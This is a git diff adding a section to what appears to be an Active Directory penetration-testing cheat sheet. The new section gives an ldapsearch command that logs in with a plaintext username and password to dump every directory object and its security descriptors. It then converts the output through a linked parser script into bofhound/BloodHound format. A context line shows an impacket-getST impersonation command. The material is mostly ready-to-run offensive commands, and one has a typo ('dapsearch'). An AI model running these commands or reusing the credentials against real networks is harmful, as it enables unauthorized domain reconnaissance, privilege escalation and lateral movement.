@@ -1025,7 +1025,24 @@ impacket-getST -dc-ip 10.1.122.209 -spn 'HTTP/DC01.millennium.corp' -impersonate
 
 -----------
 
+### Ldapsearch_to bloodhound
 
+------------
+
+- Gather data-:
+
+```bash
+ldapsearch -x -H ldap://10.1.113.233 -D 'kelly.johnson@hsm-defense.local' -w 'Lordofwar' -b "dc=hsm-defense,dc=local" -N -o ldif-wrap=no -E '!1.2.840.113556.1.4.801=::MAMCAQc=' "(&(objectClass=*))" "*" "ntsecuritydescriptor" > ldap_blood.txt;dapsearch -x -H ldap://10.1.113.233 -D 'kelly.johnson@hsm-defense.local' -w 'Lordofwar' -b "dc=hsm-defense,dc=local" -N -o ldif-wrap=no -E '!1.2.840.113556.1.4.801=::MAMCAQc=' "(&(objectClass=domain))" "*" "ntsecuritydescriptor" >> ldap_blood.txt
+```
+
+- Properly convert to bofhound format with [this](https://gist.github.com/CSpanias/df68c7f764d2fd40a9115d929c76ee39/raw/a797b4020bef960124d79d7295cb6ad1849b47a1/ldapsearch_parser.py)-:
+
+```bash
+python3 ldapsearch_parser.py ldap_blood.txt ldap2_blood.txt
+bofhound -i ldap2_blood.txt --zip
+```
+
+<img width="1138" height="870" alt="image" src="https://github.com/user-attachments/assets/cc52998b-13b8-4ae3-8710-1f62c5344680" />
 
 
 
